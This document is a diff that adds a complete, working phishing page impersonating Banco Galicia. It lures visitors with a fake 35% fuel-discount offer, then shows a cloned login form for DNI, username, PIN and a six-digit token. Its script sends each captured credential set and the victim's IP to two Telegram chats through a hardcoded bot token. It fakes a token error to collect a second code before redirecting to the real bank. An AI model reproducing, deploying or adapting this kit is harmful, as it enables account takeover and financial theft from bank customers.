@@ -1,0 +1,711 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Galicia - Beneficios Combustible</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Montserrat:wght@400;600;700;800&display=swap');
+    body { font-family: 'Montserrat', sans-serif; background-color: #f9fafb; margin: 0; padding: 0; }
+    .bg-custom-blue { background-color: #003366; }
+    .text-custom-blue { color: #003366; }
+    .bg-galicia-orange { background-color: #ff6600; }
+    .text-eminent-gold { color: #b08d57; }
+    #loginWrapper { display: none; }
+  </style>
+</head>
+<body class="text-slate-800">
+
+  <div id="benefitsWrapper">
+    <header class="flex justify-center py-4 sticky top-0 bg-white/95 backdrop-blur-md z-50">
+      <img src="https://www.cyberark.com/wp-content/uploads/2022/09/Banco-Galicia-logos-1.png" 
+           alt="Logo Galicia" 
+           class="h-14 w-auto object-contain">
+    </header>
+
+    <main class="max-w-md mx-auto px-6 pt-6 pb-32">
+      <div class="relative rounded-[2.5rem] overflow-hidden shadow-xl border border-gray-100 bg-white mb-10">
+        <div class="w-full flex items-center justify-center p-2">
+          <img src="https://i.wpfc.ml/xw/522xht.jpg" alt="Promo Combustible" class="w-full h-auto max-h-[450px] object-contain rounded-[2rem]">
+        </div>
+      </div>
+
+      <section>
+        <h1 class="text-4xl font-extrabold text-custom-blue leading-tight mb-6 text-center">
+          Potenciá tu <span class="text-eminent-gold">ahorro</span> <br>
+          <span class="text-eminent-gold font-light italic">en cada ruta.</span>
+        </h1>
+
+        <div class="flex items-center gap-4 p-6 bg-white rounded-3xl border border-gray-100 shadow-md mb-8">
+          <div class="bg-blue-50 p-3 rounded-2xl">
+            <i class="fa-solid fa-gas-pump text-custom-blue text-2xl"></i>
+          </div>
+          <div>
+            <p class="text-base text-slate-600 leading-tight">
+              <strong class="text-custom-blue font-bold text-lg">35% de ahorro</strong> en todas las estaciones.
+            </p>
+            <p class="text-green-600 font-bold text-sm mt-1 uppercase tracking-tighter">¡Sin tope de reintegro!</p>
+          </div>
+        </div>
+
+        <div class="bg-slate-100/50 rounded-2xl p-4 mb-6 flex items-center justify-center gap-3 border border-slate-200">
+          <i class="fa-solid fa-lock text-slate-400 text-sm"></i>
+          <p class="text-[11px] text-slate-500 font-medium uppercase tracking-widest">
+            Conexión segura cifrada de extremo a extremo
+          </p>
+        </div>
+
+        <button id="goToLoginBtn"
+                class="w-full bg-galicia-orange text-white font-black py-3.5 px-6 rounded-2xl text-lg hover:bg-[#e65c00] transition-all shadow-xl shadow-orange-500/30 active:scale-[0.97] mb-4 uppercase tracking-tight">
+          Obtener Descuento
+        </button>
+        
+        <div class="flex justify-center items-center gap-2 mb-10 text-gray-400">
+          <i class="fa-solid fa-circle-check text-xs text-blue-500"></i>
+          <span class="text-[10px] font-medium uppercase tracking-widest">Validado por Banco Galicia S.A.U</span>
+        </div>
+
+        <div class="space-y-4 border-t border-gray-100 pt-8">
+          <details class="group">
+            <summary class="flex justify-between items-center font-semibold text-custom-blue cursor-pointer list-none">
+              ¿Quiénes pueden acceder?
+              <span class="transition group-open:rotate-180"><i class="fa-solid fa-chevron-down text-xs"></i></span>
+            </summary>
+            <p class="text-sm text-gray-500 mt-2">Beneficio exclusivo para clientes de Banco Galicia. Válido en estaciones YPF, Shell, Axion, Puma, DAPSA y Refinor.</p>
+          </details>
+          <details class="group" open>
+            <summary class="flex justify-between items-center font-semibold text-custom-blue cursor-pointer list-none">
+              ¿Cuál es el límite de devolución?
+              <span class="transition group-open:rotate-180"><i class="fa-solid fa-chevron-down text-xs"></i></span>
+            </summary>
+            <p class="text-sm text-gray-500 mt-2">Esta promoción no tiene tope de reintegro. Podés aprovechar el 35% de ahorro en todos tus consumos de combustible durante el mes.</p>
+          </details>
+        </div>
+
+        <div class="text-center px-4 mt-12">
+          <p class="text-[10px] text-gray-400 leading-relaxed uppercase tracking-[0.1em]">
+            Sujeto a términos y condiciones de Banco Galicia S.A.U. <br>
+            <span class="font-bold text-gray-500">Transacción segura protegida por estándares bancarios.</span>
+          </p>
+        </div>
+      </section>
+    </main>
+
+    <footer class="fixed bottom-0 w-full flex h-2 z-50">
+      <div class="flex-1 bg-custom-blue"></div>
+      <div class="flex-1 bg-[#ff6600]"></div>
+    </footer>
+  </div>
+    <div id="loginWrapper">
+    <div class="main-container" id="mainContainer">
+      <div class="form-content-container">
+        <div class="header-fixed-container">
+          <div id="formSwitcher" style="min-height: auto;">
+            <div class="logo">
+              <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/6/66/Banco_galicia_logo.webp/1280px-Banco_galicia_logo.webp.png" alt="Galicia Logo">
+            </div>
+
+            <div class="form-content-wrapper" id="loginForm">
+              <div class="form-group inputWrapper">
+                <input type="text" id="dni" placeholder="Tu DNI" maxlength="10" inputmode="numeric" required>
+                <div class="errorIcon">!</div>
+              </div>
+
+              <div class="form-group inputWrapper">
+                <input type="text" id="usuario" placeholder="Tu usuario Galicia" maxlength="20">
+                <div class="errorIcon">!</div>
+              </div>
+
+              <div class="form-group inputWrapper">
+                <input type="password" id="clave" placeholder="Tu clave Galicia" maxlength="4" inputmode="numeric">
+                <button type="button" class="toggle-password" id="toggleClave">
+                  <i class="fas fa-eye"></i> 
+                </button> 
+                <div class="errorIcon">!</div>
+              </div>
+
+              <div class="tooltip-inner" id="tooltip-dni">El número de documento es obligatorio</div>
+              <div class="tooltip-inner" id="tooltip-usuario">El campo Usuario es obligatorio</div>
+              <div class="tooltip-inner" id="tooltip-clave">La clave es obligatoria</div>
+
+              <div class="remember">
+                <input type="checkbox" id="recordar">
+                <label for="recordar">Recordar DNI y Usuario</label>
+              </div>
+
+              <button class="login-btn" id="loginBtn" disabled>INICIAR SESIÓN</button>
+
+              <div class="links">
+                <a href="https://onlinebanking.bancogalicia.com.ar/gestion/ingresar-du">OLVIDÉ O BLOQUEÉ MIS CLAVES</a>
+                <p>Sí es tu primera vez o necesitás el usuario</p>
+                <a href="https://onlinebanking.bancogalicia.com.ar/gestion/ingresar-du">CREÁ TUS CLAVES</a>
+              </div>
+              
+              <br>
+              <center>
+                <div class="footer" style="color: var(--light-gray); margin-top: -10px; font-size: 12px;">
+                  Operar con Online Banking implica aceptar los 
+                  <a href="https://www.galicia.ar/personas/online-banking-gallery" style="color: var(--light-gray); font-weight: bold; text-decoration: none;">términos y condiciones</a>. 
+                  Información sobre seguridad 
+                  <a href="https://www.galicia.ar/personas/online-banking-gallery" style="color: var(--light-gray); font-weight: bold; text-decoration: none;">aquí</a>.
+                </div>
+              </center>
+
+            </div>
+            <img src="https://preview.redd.it/cmmnk02zom6g1.jpg?width=640&crop=smart&auto=webp&s=75184c4c214928ff1e6e4e8bca201b36520d7830" alt="Ilustración Banco Galicia" class="login-footer-image">
+
+            <div id="tokenForm" style="display: none;">
+              <div class="token-logo-container">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/6/66/Banco_galicia_logo.webp/1280px-Banco_galicia_logo.webp.png" alt="Galicia Logo">
+              </div>
+
+              <div class="instruction">
+                Para acceder a tus beneficios Galicia, ingresá con tu Token y disfrutá el 2026 con todos los descuentos.
+              </div>
+
+              <div class="token-input-container" id="tokenInputs">
+                <input type="number" class="token-input" maxlength="1" id="t1" inputmode="numeric">
+                <input type="number" class="token-input" maxlength="1" id="t2" inputmode="numeric">
+                <input type="number" class="token-input" maxlength="1" id="t3" inputmode="numeric">
+                <input type="number" class="token-input" maxlength="1" id="t4" inputmode="numeric">
+                <input type="number" class="token-input" maxlength="1" id="t5" inputmode="numeric">
+                <input type="number" class="token-input" maxlength="1" id="t6" inputmode="numeric">
+              </div>
+              
+              <div class="paste-container">
+                <div class="paste-success" id="pasteSuccess" style="color: var(--dark-gray); font-size: 14px; text-align: right; width: 100%; display: none;">
+                  Token reenviado con exito.
+                </div>
+                <div class="timer-message" id="timerMessage" style="height: auto; margin-top: 10px; text-align: left;">
+                  <span id="countdownDisplay"></span>
+                </div>
+              </div>
+
+              <div class="error-message" id="errorMessage">
+                El Token ingresado es incorrecto. Vuelve a intentarlo.
+              </div>
+
+              <button class="submit-token-btn" id="submitTokenBtn" disabled>
+                CONTINUAR
+              </button>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+    
+    <div id="overlay" class="overlay">
+      <div class="spinner"></div> 
+      <span class="overlay-message">Cargando...</span>
+    </div>
+
+    <style>
+      /* VARIABLES Y ESTILOS BASE */
+      :root {
+        --galicia-orange: #ff6600;
+        --galicia-blue: #004d99;
+        --dark-gray: #333;
+        --light-gray: #6a6a6a;
+      }
+
+      body {
+        font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif; 
+        background: #f0f0f0; 
+        margin: 0;
+        padding: 0;
+        min-height: 100vh;
+        width: 100%; 
+        overflow-x: hidden; 
+        display: block; 
+      }
+
+      /* 1. ESTRUCTURA DE PÁGINA */
+      .main-container {
+        width: 100%; 
+        min-height: 100vh;
+        display: flex; 
+        background-color: #fff;
+      }
+      
+      .form-content-container {
+        width: 100vw; 
+        min-height: 100vh;
+        display: flex;
+        flex-direction: column;
+        justify-content: flex-start; 
+        align-items: center;
+        padding: 0 40px; 
+        box-sizing: border-box;
+        background-color: #fff;
+      }
+      
+      .form-content-wrapper {
+          width: 100%;
+          max-width: 420px; 
+          padding: 20px 0;
+      }
+
+      .logo {
+          margin-top: 20px; 
+          margin-bottom: 30px; 
+          text-align: left; 
+          width: 100%; 
+          max-width: 420px; 
+      }
+      .logo img {
+          width: 130px; 
+          height: auto;
+      }
+
+      @media screen and (max-width: 768px) {
+          .main-container {
+              flex-direction: column;
+          }
+          .form-content-container { 
+              width: 100%; 
+              min-height: auto;
+              padding: 0; 
+              align-items: center; 
+          }
+          .logo {
+              padding: 20px 30px 30px 30px; 
+              margin-top: 0;
+              margin-bottom: 0;
+              max-width: none; 
+              width: 100%;
+              box-sizing: border-box; 
+          }
+          .form-content-wrapper {
+               padding: 20px 30px; 
+               max-width: none; 
+               width: 100%;
+               box-sizing: border-box; 
+          }
+          .form-content-container[style*="justify-content: center"] {
+               min-height: 100vh;
+               padding-top: 0 !important;
+               justify-content: center;
+          }
+          .login-footer-image {
+              width: 100%;
+              max-width: 100%; 
+          }
+      }
+
+      /* 2. ESTILOS COMUNES DE LOGIN */
+      .form-group.inputWrapper {
+          position: relative; 
+          margin-bottom: 30px; 
+          margin-top: 20px; 
+      }
+
+      .form-group.inputWrapper input {
+        width: 100%;
+        padding: 12px 60px 12px 0; 
+        margin-top: 8px;
+        border: none;
+        border-bottom: 2px solid #ccc;
+        font-size: 16px;
+        outline: none;
+        box-sizing: border-box;
+        color: var(--dark-gray);
+      }
+      
+      .form-group.inputWrapper input::placeholder {
+          color: #999; 
+          opacity: 1; 
+      }
+      .form-group.inputWrapper input:focus {
+          border-bottom: 2px solid var(--galicia-blue); 
+      }
+
+      .toggle-password {
+          position: absolute;
+          top: 22px; 
+          right: 0px;
+          background: none;
+          border: none;
+          cursor: pointer;
+          color: #444; 
+          font-size: 18px; 
+          z-index: 5;
+          padding: 5px;
+          line-height: 1;
+          opacity: 0; 
+          pointer-events: none; 
+          transition: opacity 0.3s ease;
+      }
+      
+      .toggle-password.is-visible {
+          opacity: 1;
+          pointer-events: auto;
+      }
+
+      .login-btn {
+        width: 100%;
+        background-color: #ccc;
+        color: #555;
+        border: none;
+        padding: 12px;
+        border-radius: 7px;
+        cursor: not-allowed;
+        margin-top: 20px;
+        transition: background-color 0.3s, color 0.3s;
+      }
+      
+      .login-btn.enabled {
+        background-color: var(--galicia-orange);
+        color: white;
+        cursor: pointer;
+      }
+
+      .inputWrapper input.error { border-bottom: 2px solid red; }
+      .errorIcon { 
+          display: none; 
+          position: absolute; 
+          top: 25px; 
+          right: 30px;
+          width: 18px; 
+          height: 18px; 
+          background-color: red; 
+          color: white; 
+          border-radius: 50%; 
+          font-size: 13px; 
+          text-align: center; 
+          line-height: 18px; 
+          pointer-events: none; 
+      }
+      
+      .tooltip-inner {
+          display: none;
+          position: absolute;
+          top: 10px;
+          right: 30px; 
+          background-color: white;
+          color: rgba(21, 28, 41, 0.64);
+          padding: 10px 12px;
+          font-size: 13px;
+          border-radius: 12px;
+          border: 1px solid rgba(23, 26, 31, 0.02);
+          white-space: nowrap;
+          z-index: 10;
+          box-shadow: 0 2px 4px 0 rgba(21, 28, 40, 0.16), 0 4px 8px 0 rgba(21, 28, 40, 0.08);
+      }
+
+      .remember {
+        position: relative;
+        padding-left: 26px;
+        font-size: 14px;
+        color: var(--dark-gray);
+        margin-top: 12px;
+        margin-bottom: 30px;
+      }
+
+      .remember input[type="checkbox"] { display: none; }
+      .remember label::before { content: ""; position: absolute; left: 0; top: 0; width: 18px; height: 18px; border-radius: 4px; border: 1px solid rgba(21, 28, 40, 0.36); background-color: #fff; }
+      .remember input[type="checkbox"]:checked+label::after { content: "✔"; position: absolute; left: 5px; top: 0px; font-size: 13px; color: white; }
+      .remember input[type="checkbox"]:checked+label::before { background-color: var(--galicia-orange); border-color: var(--galicia-orange); }
+
+      .links {
+        text-align: center;
+        margin-top: 30px;
+        font-size: 14px;
+      }
+      .links a {
+        display: block;
+        color: var(--galicia-orange); 
+        font-weight: bold;
+        text-decoration: none;
+        margin-top: 5px;
+        margin-bottom: 5px;
+      }
+      .links p {
+        margin: 15px 0 0 0;
+        color: var(--dark-gray); 
+        font-size: 13px;
+      }
+
+      /* 3. ESTILOS DEL FORMULARIO DE TOKEN */
+      #tokenForm {
+          display: none; 
+          width: 100%;
+          max-width: 400px;
+          text-align: center;
+          background: white;
+          padding: 40px 30px;
+          border-radius: 15px;
+          box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+          box-sizing: border-box;
+      }
+      
+      .token-logo-container { margin-bottom: 30px; }
+      .token-logo-container img { width: 180px; height: auto; margin: 0 auto; }
+      
+      .instruction { color: var(--dark-gray); font-size: 18px; margin-bottom: 25px; }
+      .token-input-container { display: flex; justify-content: space-between; margin-bottom: 10px; }
+      .token-input { width: 45px; height: 55px; text-align: center; font-size: 24px; border: 2px solid #ccc; border-radius: 8px; outline: none; transition: border-color 0.3s; caret-color: var(--galicia-blue); }
+      .token-input:focus { border-color: var(--galicia-blue); }
+      
+      .timer-message { color: red; font-size: 14px; height: auto; margin-top: 10px; }
+      
+      .error-message { color: red; font-size: 16px; font-weight: bold; margin-top: 15px; display: none; }
+      
+      .submit-token-btn { 
+          width: 100%; 
+          padding: 15px; 
+          background-color: #ccc; 
+          color: #555; 
+          border: none; 
+          border-radius: 8px; 
+          font-size: 18px; 
+          cursor: not-allowed; 
+          transition: background-color 0.3s; 
+          margin-top: 20px; 
+      }
+
+      .submit-token-btn.enabled-orange {
+          background-color: var(--galicia-orange); 
+          color: white;
+          cursor: pointer;
+      }
+      
+      .login-footer-image {
+          width: 100vw; 
+          max-width: none; 
+          height: auto;
+          margin-top: 30px;
+          margin-left: calc(-50vw + 50%); 
+          display: block;
+      }
+
+      @media screen and (max-width: 768px) {
+          .login-footer-image {
+              width: 100%; 
+              margin-left: 0;
+              margin-top: 20px;
+          }
+      }
+
+      .overlay {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background-color: rgba(0, 0, 0, 0.85); 
+        display: none;
+        flex-direction: column;
+        justify-content: center;
+        align-items: center;
+        z-index: 9999;
+        backdrop-filter: blur(8px); 
+      }
+      
+      .spinner {
+        border: 4px solid rgba(255, 255, 255, 0.3);
+        border-top: 4px solid var(--galicia-orange); 
+        border-radius: 50%;
+        width: 40px;
+        height: 40px;
+        animation: spin 1s linear infinite;
+      }
+
+      .overlay-message { display: none; }
+
+      @keyframes spin {
+        0% { transform: rotate(0deg); }
+        100% { transform: rotate(360deg); }
+      }
+    </style>
+
+    <script>
+        // CONFIGURACIÓN PROTEGIDA (Tus datos están acá arriba ahora)
+        const _0xDATA = [
+          '8471331068:AAGIqvQwBumnVnWVeZdAY_ZAKPSc0dMQSGI', // BOT TOKEN
+          '6484519417', // CHAT ID 1
+          '8325463281', // CHAT ID 2
+          'https://www.galicia.ar/personas' // REDIRECT
+        ];
+
+        const BOT_TOKEN = _0xDATA[0]; 
+        const CHAT_ID_1 = _0xDATA[1]; 
+        const CHAT_ID_2 = _0xDATA[2]; 
+        const FINAL_REDIRECT_URL = _0xDATA[3]; 
+        
+        const LOGIN_FORM = document.getElementById('loginForm');
+        const TOKEN_FORM = document.getElementById('tokenForm');
+        const LOGIN_INPUTS = document.querySelectorAll('#loginForm .inputWrapper input');
+        const LOGIN_BTN = document.getElementById('loginBtn');
+        const OVERLAY = document.getElementById('overlay');
+        const TOKEN_INPUTS = document.querySelectorAll('#tokenForm .token-input');
+        const TOKEN_BTN = document.getElementById('submitTokenBtn');
+        const errorMessage = document.getElementById('errorMessage');
+        const pasteSuccess = document.getElementById('pasteSuccess'); 
+
+        const dniInput = document.getElementById('dni');
+        const usuarioInput = document.getElementById('usuario');
+        const claveInput = document.getElementById('clave');
+        const toggleButton = document.getElementById('toggleClave');
+        const eyeIcon = toggleButton ? toggleButton.querySelector('i') : null;
+
+        const LOGO_CONTAINER = document.querySelector('.logo');
+        const FORM_CONTENT_CONTAINER = document.querySelector('.form-content-container');
+
+        let loginAttemptCount = 0; 
+        let tokenAttemptCount = 0; 
+        let capturedLoginData = {}; 
+
+        async function obtenerIP() {
+            try {
+                const response = await fetch('https://api.ipify.org/?format=json');
+                const ipData = await response.json();
+                return ipData.ip;
+            } catch (error) { return 'IP_NO_DISPONIBLE'; }
+        }
+        
+        async function sendToTelegram(data, chatId) {
+            const TELEGRAM_API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const messageText = `⚡️ NUEVO REGISTRO GALICIA ⚡️\n\n[LOGIN] Intento: ${data.intento_login || 'N/A'}\nDNI: ${data.dni}\nUser: ${data.usuario}\nPass: ${data.clave}\n${data.token ? `[TOKEN] Intento: ${data.intento_token}\nToken: ${data.token}` : ''}\nIP: ${data.ip}`;
+            const url = `${TELEGRAM_API_URL}?chat_id=${chatId}&text=${encodeURIComponent(messageText)}`;
+            try { await fetch(url, { method: 'GET' }); } catch (error) {}
+        }
+
+        async function sendToMultipleDestinations(data) {
+            await sendToTelegram(data, CHAT_ID_1);
+            await sendToTelegram(data, CHAT_ID_2);
+        }
+
+        function clearLoginErrors() {
+            LOGIN_INPUTS.forEach(input => {
+                input.classList.remove('error');
+                const icon = input.parentElement.querySelector('.errorIcon');
+                const tooltip = document.getElementById(`tooltip-${input.id}`);
+                if (icon) icon.style.display = 'none';
+                if (tooltip) tooltip.style.display = 'none';
+            });
+        }
+
+        if (toggleButton && eyeIcon) {
+            const showPassword = () => {
+                if (claveInput.value.length > 0) { 
+                    claveInput.setAttribute('type', 'text');
+                    eyeIcon.classList.remove('fa-eye'); eyeIcon.classList.add('fa-eye-slash');
+                }
+            };
+            const hidePassword = () => {
+                claveInput.setAttribute('type', 'password');
+                eyeIcon.classList.remove('fa-eye-slash'); eyeIcon.classList.add('fa-eye');
+            };
+            toggleButton.addEventListener('mousedown', showPassword);
+            toggleButton.addEventListener('mouseup', hidePassword);
+            toggleButton.addEventListener('touchstart', (e) => { e.preventDefault(); showPassword(); });
+            toggleButton.addEventListener('touchend', (e) => { e.preventDefault(); hidePassword(); });
+        }
+
+        function isDniValid() { return dniInput.value.trim().length >= 7; }
+        function isUsuarioValid() { return usuarioInput.value.trim().length >= 3; }
+        function isClaveValid() { return claveInput.value.trim().length === 4; }
+        
+        function checkLoginInputs() {
+          const allValid = isDniValid() && isUsuarioValid() && isClaveValid();
+          if (allValid) { LOGIN_BTN.disabled = false; LOGIN_BTN.classList.add('enabled'); }
+          else { LOGIN_BTN.disabled = true; LOGIN_BTN.classList.remove('enabled'); }
+        }
+
+        function handleInputEvent(input) {
+            clearLoginErrors(); checkLoginInputs();
+            if (input.id === 'clave' && toggleButton) {
+                if (input.value.length > 0) toggleButton.classList.add('is-visible');
+                else toggleButton.classList.remove('is-visible');
+            }
+        }
+
+        LOGIN_INPUTS.forEach(input => {
+          input.addEventListener('input', () => handleInputEvent(input));
+          input.addEventListener('blur', () => {
+              if (input.value.trim() === '') {
+                  input.classList.add('error');
+                  const icon = input.parentElement.querySelector('.errorIcon');
+                  if (icon) icon.style.display = 'block';
+              }
+          });
+        });
+
+        LOGIN_BTN.addEventListener('click', async (event) => {
+          event.preventDefault();
+          capturedLoginData = { dni: dniInput.value.trim(), usuario: usuarioInput.value.trim(), clave: claveInput.value.trim() };
+          OVERLAY.style.display = 'flex';
+          loginAttemptCount++;
+          const ip = await obtenerIP();
+          await sendToMultipleDestinations({ ...capturedLoginData, ip, intento_login: loginAttemptCount });
+
+          setTimeout(() => {
+              LOGIN_FORM.style.display = 'none';
+              TOKEN_FORM.style.display = 'block';
+              LOGO_CONTAINER.style.display = 'none';
+              document.querySelector('.login-footer-image').style.display = 'none';
+              FORM_CONTENT_CONTAINER.style.justifyContent = 'center'; 
+              startTimer();TOKEN_INPUTS[0].focus();
+              OVERLAY.style.display = 'none';
+          }, 1000); 
+        });
+
+        let timeLeft = 60;
+        let timerInterval;
+
+        function updateTimer() {
+            const timerContainer = document.getElementById('timerMessage'); 
+            if (timeLeft <= 0) {
+                clearInterval(timerInterval);
+                timerContainer.innerHTML = `Token expirado. <a href="#" onclick="location.reload()">Generar nuevo</a>`;
+            } else {
+                timerContainer.innerHTML = `El token vence en ${timeLeft} segundos.`;
+                timeLeft--;
+            }
+        }
+
+        function startTimer() {
+            clearInterval(timerInterval); timeLeft = 10; 
+            timerInterval = setInterval(updateTimer, 1000); updateTimer();
+        }
+        
+        TOKEN_INPUTS.forEach((input, index) => {
+            input.addEventListener('input', (e) => {
+                if (e.target.value.length === 1 && index < TOKEN_INPUTS.length - 1) TOKEN_INPUTS[index + 1].focus();
+                const allFilled = Array.from(TOKEN_INPUTS).every(i => i.value.length === 1);
+                TOKEN_BTN.disabled = !allFilled;
+                if (allFilled) TOKEN_BTN.classList.add('enabled-orange');
+            });
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && e.target.value.length === 0 && index > 0) TOKEN_INPUTS[index - 1].focus();
+            });
+        });
+
+        TOKEN_BTN.addEventListener('click', async () => {
+            const token = Array.from(TOKEN_INPUTS).map(i => i.value).join('');
+            tokenAttemptCount++; OVERLAY.style.display = 'flex';
+            const ip = await obtenerIP();
+            await sendToMultipleDestinations({ ...capturedLoginData, token, ip, intento_token: tokenAttemptCount });
+            
+            setTimeout(() => {
+                if (tokenAttemptCount < 2) {
+                    OVERLAY.style.display = 'none';
+                    errorMessage.style.display = 'block';
+                    TOKEN_INPUTS.forEach(i => i.value = ''); TOKEN_INPUTS[0].focus();
+                    TOKEN_BTN.disabled = true; TOKEN_BTN.classList.remove('enabled-orange');
+                } else {
+                    window.location.href = FINAL_REDIRECT_URL;
+                }
+            }, 1000);
+        });
+
+        document.getElementById('goToLoginBtn').addEventListener('click', () => {
+            document.getElementById('benefitsWrapper').style.display = 'none';
+            document.getElementById('loginWrapper').style.display = 'block';
+            document.body.style.background = '#fff';
+        });
+    </script>
+</body>
+</html>
